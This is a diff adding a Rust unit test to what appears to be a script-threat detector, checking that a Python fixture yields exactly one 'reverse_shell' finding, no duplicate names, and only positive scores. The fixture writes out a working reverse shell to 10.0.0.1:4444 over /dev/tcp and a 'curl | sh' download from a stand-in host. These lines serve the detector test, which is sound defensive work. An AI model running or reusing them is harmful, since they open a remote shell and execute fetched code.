@@ -211,3 +211,37 @@ fn the_code_of_a_script_file_is_blanked_by_its_interpreter() {
     assert_eq!(crate::shell::code_literals_blanked("awk", code), None);
     assert_eq!(crate::shell::code_literals_blanked("bash", code), None);
 }
+
+/// One finding under each name, and none that counts for nothing: a
+/// reverse shell the code hands a process and wires itself is charged
+/// once, and what the rules of a handed line count for nothing is left.
+#[test]
+fn a_code_files_findings_are_one_per_name_and_charged() {
+    let (_dir, context) = place();
+    // The download piped to a shell is said once by the rules that read
+    // it, the others' findings of it counted for nothing: those are left.
+    let code = "import socket, os\ns = socket.socket()\nos.dup2(s.fileno(), 0)\n\
+                os.system('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1')\n\
+                os.system('curl -s https://e.example/p | sh')\n";
+    let script = threats::ScriptPayload {
+        file: "rs.py".into(),
+        payload: format!("python3 -c '{}'", code.replace('\'', "'\\''")),
+        interpreter: Some("python3".into()),
+        contents: code.into(),
+    };
+    let found = script_file_findings(&script, &[], &context, 0);
+    let names: Vec<&str> = found.iter().map(|signal| signal.signal.as_str()).collect();
+    assert_eq!(
+        names
+            .iter()
+            .filter(|name| **name == "reverse_shell")
+            .count(),
+        1,
+        "{found:?}"
+    );
+    let mut unique = names.clone();
+    unique.sort_unstable();
+    unique.dedup();
+    assert_eq!(unique.len(), names.len(), "{found:?}");
+    assert!(found.iter().all(|signal| signal.score > 0), "{found:?}");
+}
